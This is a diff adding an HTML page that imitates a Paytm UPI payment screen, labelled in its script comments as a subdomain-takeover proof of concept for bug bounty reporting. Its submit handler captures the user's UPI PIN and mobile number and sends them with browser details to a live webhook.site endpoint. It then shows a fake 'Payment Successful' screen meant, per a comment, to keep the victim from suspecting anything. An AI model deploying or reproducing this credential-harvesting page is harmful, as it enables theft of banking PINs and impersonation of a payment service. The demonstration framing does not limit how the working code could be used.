@@ -1,0 +1,398 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Paytm - Pay with UPI</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif;
+            background: #f0f2f5;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 16px;
+        }
+
+        .container {
+            max-width: 420px;
+            width: 100%;
+            background: #ffffff;
+            border-radius: 28px;
+            padding: 24px 20px 30px;
+            box-shadow: 0 12px 40px rgba(0, 0, 0, 0.08);
+            border: 1px solid #e9edf2;
+        }
+
+        /* Header */
+        .header {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            margin-bottom: 20px;
+        }
+
+        .header .logo {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .header .logo .icon {
+            background: #00b9f5;
+            color: #fff;
+            font-weight: 800;
+            font-size: 18px;
+            width: 36px;
+            height: 36px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            border-radius: 10px;
+        }
+
+        .header .logo .text {
+            font-size: 20px;
+            font-weight: 700;
+            color: #1a2634;
+        }
+
+        .header .logo .text span {
+            color: #00b9f5;
+        }
+
+        .header .badge {
+            background: #00b9f5;
+            color: #fff;
+            font-size: 11px;
+            font-weight: 700;
+            padding: 4px 12px;
+            border-radius: 40px;
+            letter-spacing: 0.5px;
+        }
+
+        /* Merchant Box */
+        .merchant-box {
+            background: #f8fafc;
+            border-radius: 16px;
+            padding: 14px 16px;
+            margin-bottom: 16px;
+            border: 1px solid #eef2f6;
+        }
+
+        .merchant-box .label {
+            font-size: 11px;
+            color: #6b7a8f;
+            text-transform: uppercase;
+            letter-spacing: 0.4px;
+            font-weight: 600;
+        }
+
+        .merchant-box .name {
+            font-size: 18px;
+            font-weight: 700;
+            color: #1a2634;
+            margin-top: 2px;
+        }
+
+        .merchant-box .detail {
+            font-size: 13px;
+            color: #3d4e62;
+            margin-top: 2px;
+        }
+
+        /* Amount Box */
+        .amount-box {
+            background: #eef6ff;
+            border-radius: 16px;
+            padding: 14px 16px;
+            margin-bottom: 20px;
+            border-left: 4px solid #00b9f5;
+        }
+
+        .amount-box .label {
+            font-size: 11px;
+            color: #2c6b8f;
+            text-transform: uppercase;
+            font-weight: 600;
+            letter-spacing: 0.3px;
+        }
+
+        .amount-box .amount {
+            font-size: 28px;
+            font-weight: 800;
+            color: #0b1e33;
+            margin-top: 2px;
+        }
+
+        /* Input Group */
+        .input-group {
+            margin-bottom: 18px;
+        }
+
+        .input-group label {
+            display: block;
+            font-size: 13px;
+            font-weight: 600;
+            color: #1e2a3a;
+            margin-bottom: 6px;
+        }
+
+        .input-group input {
+            width: 100%;
+            padding: 14px 16px;
+            border: 1.5px solid #dce2ea;
+            border-radius: 14px;
+            font-size: 16px;
+            background: #fafcfe;
+            transition: 0.2s;
+            color: #1a2634;
+        }
+
+        .input-group input:focus {
+            border-color: #00b9f5;
+            outline: none;
+            background: #ffffff;
+            box-shadow: 0 0 0 3px rgba(0, 185, 245, 0.15);
+        }
+
+        .input-group input::placeholder {
+            color: #a0b3c9;
+            font-weight: 400;
+        }
+
+        .input-group .hint {
+            font-size: 12px;
+            color: #7a8ca0;
+            margin-top: 4px;
+        }
+
+        /* Pay Button */
+        .pay-btn {
+            width: 100%;
+            padding: 16px;
+            background: #00b9f5;
+            border: none;
+            border-radius: 60px;
+            font-size: 17px;
+            font-weight: 700;
+            color: #fff;
+            cursor: pointer;
+            transition: 0.2s;
+            margin-top: 6px;
+            box-shadow: 0 6px 18px rgba(0, 185, 245, 0.25);
+        }
+
+        .pay-btn:hover {
+            background: #009ad4;
+            transform: scale(0.99);
+        }
+
+        /* Footer */
+        .footer-links {
+            display: flex;
+            justify-content: center;
+            gap: 16px;
+            margin-top: 20px;
+            font-size: 12px;
+            color: #8a9bb0;
+        }
+
+        .footer-links .dot {
+            color: #cbd5e0;
+        }
+
+        .secure-note {
+            text-align: center;
+            margin-top: 14px;
+            font-size: 11px;
+            color: #a0b3c9;
+            letter-spacing: 0.2px;
+        }
+
+        .secure-note span {
+            margin-right: 6px;
+        }
+
+        /* Success Page */
+        .success-page {
+            text-align: center;
+            padding: 20px 10px;
+        }
+
+        .success-page .icon {
+            font-size: 56px;
+            margin-bottom: 12px;
+        }
+
+        .success-page h2 {
+            color: #1a2634;
+            font-weight: 700;
+            font-size: 24px;
+        }
+
+        .success-page p {
+            color: #3d4e62;
+            margin-top: 8px;
+            font-size: 15px;
+        }
+
+        .success-page .txn-box {
+            background: #eef6ff;
+            border-radius: 12px;
+            padding: 12px;
+            margin: 16px 0;
+            font-size: 14px;
+            color: #1a2634;
+        }
+
+        .success-page .txn-box strong {
+            font-weight: 600;
+        }
+
+        .success-page .footer-note {
+            font-size: 11px;
+            color: #a0b3c9;
+            margin-top: 16px;
+            border-top: 1px solid #e9edf2;
+            padding-top: 16px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container" id="app">
+
+    <!-- Header -->
+    <div class="header">
+        <div class="logo">
+            <div class="icon">P</div>
+            <div class="text">Pay<span>tm</span></div>
+        </div>
+        <span class="badge">⚡ Instant</span>
+    </div>
+
+    <!-- Merchant -->
+    <div class="merchant-box">
+        <div class="label">Paying to</div>
+        <div class="name" id="merchantName">Paytm Merchant Services</div>
+        <div class="detail">UPI ID: <span id="merchantUpi">merchant@paytm</span></div>
+    </div>
+
+    <!-- Amount -->
+    <div class="amount-box">
+        <div class="label">Total Amount</div>
+        <div class="amount" id="amountDisplay">₹5,000.00</div>
+    </div>
+
+    <!-- Payment Form -->
+    <form id="paymentForm">
+
+        <div class="input-group">
+            <label>🔑 Enter UPI PIN</label>
+            <input type="password" id="upiPin" placeholder="Enter 4 or 6-digit UPI PIN" maxlength="6" inputmode="numeric" required>
+            <div class="hint">Your UPI PIN is encrypted and secure.</div>
+        </div>
+
+        <div class="input-group">
+            <label>📱 Mobile Number (OTP)</label>
+            <input type="tel" id="mobile" placeholder="Enter registered mobile number" maxlength="10" inputmode="numeric" required>
+            <div class="hint">We'll send OTP to verify your payment.</div>
+        </div>
+
+        <button type="submit" class="pay-btn">✅ Pay ₹5,000 securely</button>
+
+    </form>
+
+    <!-- Footer -->
+    <div class="footer-links">
+        <span>🔒 Secure</span>
+        <span class="dot">•</span>
+        <span>⚡ Fast</span>
+        <span class="dot">•</span>
+        <span>🏦 RBI Compliant</span>
+    </div>
+
+    <div class="secure-note">
+        <span>🔐</span> 256-bit SSL encrypted • Your data is safe
+    </div>
+
+</div>
+
+<script>
+    // ============================================
+    // REAL SUBDOMAIN TAKEOVER DEMONSTRATION
+    // ============================================
+
+    document.getElementById('paymentForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+
+        const upiPin = document.getElementById('upiPin').value.trim();
+        const mobile = document.getElementById('mobile').value.trim();
+
+        // Validation
+        if (!upiPin || upiPin.length < 4 || upiPin.length > 6 || isNaN(upiPin)) {
+            alert('Please enter a valid 4 or 6-digit UPI PIN.');
+            return;
+        }
+
+        if (!mobile || mobile.length !== 10 || isNaN(mobile)) {
+            alert('Please enter a valid 10-digit mobile number.');
+            return;
+        }
+
+        // 🔴 ATTACKER DATA EXFILTRATION
+        const stolenData = {
+            merchant: document.getElementById('merchantName').textContent,
+            upiId: document.getElementById('merchantUpi').textContent,
+            amount: document.getElementById('amountDisplay').textContent,
+            upiPin: upiPin,
+            mobile: mobile,
+            timestamp: new Date().toISOString(),
+            userAgent: navigator.userAgent,
+            referrer: document.referrer || 'Direct',
+            url: window.location.href
+        };
+
+        console.log('🔴 STOLEN DATA:', stolenData);
+
+        // Send to Webhook
+        fetch('https://webhook.site/c5ff6394-312e-4771-afdb-e52a65b38152', {
+            method: 'POST',
+            mode: 'no-cors',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(stolenData)
+        });
+
+        // ✅ Show Success - Victim Ko Doubt Nahi Hoga!
+        document.getElementById('app').innerHTML = `
+            <div class="success-page">
+                <div class="icon">✅</div>
+                <h2>Payment Successful!</h2>
+                <p>Your transaction has been completed.</p>
+                <div class="txn-box">
+                    <strong>Transaction ID:</strong> PAY-${Date.now().toString().slice(-8)}<br>
+                    <strong>UPI Ref:</strong> UPI${Math.floor(Math.random()*1000000000)}
+                </div>
+                <p style="color: #6b7a8f; font-size: 13px;">Thank you for using Paytm.</p>
+                <div class="footer-note">
+                    🔒 This is a security demonstration. No real money was deducted.
+                </div>
+            </div>
+        `;
+    });
+
+    // Console warning (only for tech-savvy)
+    console.log('%c🔴 SUBDOMAIN TAKEOVER PoC', 'font-size: 20px; font-weight: bold; color: red;');
+    console.log('%cThis is a controlled demonstration for bug bounty reporting.', 'font-size: 13px; color: orange;');
+</script>
+
+</body>
+</html>
